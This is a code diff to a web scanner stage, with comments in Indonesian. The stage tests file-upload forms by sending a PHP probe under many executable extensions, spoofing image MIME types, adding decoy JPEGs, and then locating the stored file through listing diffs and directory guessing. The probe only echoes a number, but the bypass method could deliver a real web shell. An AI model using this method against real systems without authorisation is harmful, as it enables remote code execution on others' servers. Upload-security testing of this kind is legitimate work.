@@ -4,43 +4,82 @@ import re
 import time
 import hashlib
 import random
-from urllib.parse import urlparse
 from core.stage import BaseStage
 from core.context import ScanContext
 from core.http import record_status, polite_delay, stage_budget_ok
-from stages.s6_control import locate_stored_file, jpeg_bytes
-
-def locate_probe_url(ctx: ScanContext, res, final_filename: str, action_url: str):
-    base = str(ctx.target.base_url).rstrip("/")
-    candidates = []
-
-    for c in re.findall(r"""["']?([\w\-/\.%]*""" + re.escape(final_filename) + r""")["']?""", res.text):
-        if c not in candidates:
-            candidates.append(c)
-
-    parsed_action = urlparse(action_url)
-    action_dir = "/".join(parsed_action.path.split("/")[:-1]) + "/"
-    dirs = [
-        action_dir, "/uploads/", "/files/", "/doc/",
-        "/media/", "/images/", "/assets/", "/gallery/", "/uploads/gallery/"
-    ]
-    for d in dirs:
-        cand = base + d + final_filename
-        if cand not in candidates:
-            candidates.append(cand)
-
-    for cand in candidates:
-        test_url = cand if cand.startswith("http") else base + "/" + cand.lstrip("/")
-        try:
-            vr = ctx.client.get(test_url)
-            if vr.status_code == 200 and ("1337" in vr.text or "<?php" in vr.text):
-                return test_url
-        except Exception:
-            continue
-    return None
+from stages.s6_control import locate_stored_file, jpeg_bytes, snapshot_files, listing_pages
 
 PROBE = b"<?php echo 7*191; ?>"
 EXEC_MAP_EXTS = [".php", ".php5", ".phtml", ".php2", ".php7", ".phar", ".inc", ".shtml"]
+
+
+def find_probe_file(ctx, res, final_filename, ext, pages, before_snapshot, action_url):
+    """P6-3: cari file probe baru, abaikan file yang sudah ada sebelum upload."""
+    base = str(ctx.target.base_url).rstrip("/")
+    ext_clean = ext.lstrip(".")
+
+    def _is_new(path_or_name):
+        name = path_or_name.rsplit("/", 1)[-1]
+        return not (before_snapshot and name in before_snapshot)
+
+    # 1. Nama persis di response
+    for c in re.findall(r"""["']?([\w\-/\.%]*""" + re.escape(final_filename) + r""")["']?""", res.text):
+        if not _is_new(c):
+            continue
+        u = c if c.startswith("http") else base + "/" + c.lstrip("/")
+        try:
+            vr = ctx.client.get(u)
+            if vr.status_code == 200:
+                return u
+        except Exception:
+            pass
+
+    # 2. Kandidat umum berekstensi sama di response
+    if ext_clean:
+        pat = r"""["']?([\w\-/\.%]+\.""" + re.escape(ext_clean) + r""")["']?"""
+        for c in re.findall(pat, res.text, re.I):
+            if not _is_new(c):
+                continue
+            low = c.lower()
+            if any(bad in low for bad in ("index", "config", "logout", "login",
+                                           "header", "footer", "main.", "home.")):
+                continue
+            u = c if c.startswith("http") else base + "/" + c.lstrip("/")
+            try:
+                vr = ctx.client.get(u)
+                if vr.status_code == 200:
+                    return u
+            except Exception:
+                pass
+
+    # 3. Listing diff
+    after = snapshot_files(ctx, pages)
+    new_files = after - (before_snapshot or set())
+    for name in new_files:
+        if ext_clean and not name.endswith(ext):
+            continue
+        for d in ["/uploads/gallery/", "/uploads/", "/gallery/", "/images/",
+                  "/files/", "/media/", "/assets/"]:
+            u = base + d + name
+            try:
+                vr = ctx.client.get(u)
+                if vr.status_code == 200:
+                    return u
+            except Exception:
+                pass
+
+    # 4. Blind probing nama kiriman
+    for d in ["/uploads/gallery/", "/uploads/", "/gallery/", "/images/",
+              "/files/", "/media/", "/assets/"]:
+        u = base + d + final_filename
+        try:
+            vr = ctx.client.get(u)
+            if vr.status_code == 200:
+                return u
+        except Exception:
+            pass
+
+    return None
 
 class S7Payload(BaseStage):
     @property
@@ -60,6 +99,7 @@ class S7Payload(BaseStage):
         ajax_headers = {"X-Requested-With": "XMLHttpRequest"}
 
         sent_md5 = hashlib.md5(PROBE).hexdigest()
+        pages = listing_pages(ctx, form)
 
         # 1. File kustom user (kalau ada)
         if ctx.local_file_path and os.path.exists(ctx.local_file_path):
@@ -69,6 +109,7 @@ class S7Payload(BaseStage):
 
             mime_user = "image/jpeg" if ctx.gates.get("G-MIME") else "application/octet-stream"
             print(f"      -> Mengunggah file kustom: {user_filename} ({mime_user})")
+
             if form.get("array_field") or field_name.endswith("[]"):
                 files_user = [(field_name, (user_filename, user_content, mime_user))]
             else:
@@ -89,38 +130,43 @@ class S7Payload(BaseStage):
             except Exception as e:
                 print(f"         [!] Error upload file user: {e}")
 
-        # 2. P5-14: exec_map per ekstensi dengan probe 7*191
+        # 2. P5-14 + P6-3: exec_map per ekstensi
         exec_map = {}
         first_stored_attempt = None
         exec_attempt = None
         mime_probe = "image/jpeg" if ctx.gates.get("G-MIME") else "application/octet-stream"
         req_count = 0
 
+        before = snapshot_files(ctx, pages)
+
         for ext in EXEC_MAP_EXTS:
             req_count += 1
             if not stage_budget_ok(ctx, 7, req_count):
                 print("      [!] Budget request Tahap 7 habis atau diblokir. Berhenti.")
                 break
+
             final_filename = f"probe{ext}"
             polite_delay(0.5, 1.2)
 
-            if form.get("array_field") or field_name.endswith("[]"):
-                files = [
-                    (field_name, ("safe.jpg", jpeg_bytes(), "image/jpeg")),
-                    (field_name, (final_filename, PROBE, mime_probe)),
-                ]
-            else:
-                files = {field_name: (final_filename, PROBE, mime_probe)}
-            print(f"      -> Probe {final_filename} ({mime_probe})")
-
             try:
+                if form.get("array_field") or field_name.endswith("[]"):
+                    files = [
+                        (field_name, ("safe.jpg", jpeg_bytes(), "image/jpeg")),
+                        (field_name, (final_filename, PROBE, mime_probe)),
+                    ]
+                else:
+                    files = {field_name: (final_filename, PROBE, mime_probe)}
+
                 res = ctx.client.post(action_url, files=files, data=data_fields, headers=ajax_headers)
                 record_status(ctx, res.status_code)
 
-                stored_url = locate_probe_url(ctx, res, final_filename, action_url)
+                stored_url = find_probe_file(
+                    ctx, res, final_filename, ext, pages, before, action_url
+                )
 
                 if not stored_url:
                     exec_map[ext] = "404"
+                    print(f"         {ext:8s} -> 404")
                     continue
 
                 vr = ctx.client.get(stored_url)
@@ -150,6 +196,9 @@ class S7Payload(BaseStage):
                     first_stored_attempt = attempt
                 if exec_map[ext] == "EXEC" and exec_attempt is None:
                     exec_attempt = attempt
+
+                # update snapshot supaya ext berikutnya bisa lihat file baru lagi
+                before = snapshot_files(ctx, pages)
 
             except Exception as e:
                 print(f"         [!] Error probe {ext}: {e}")
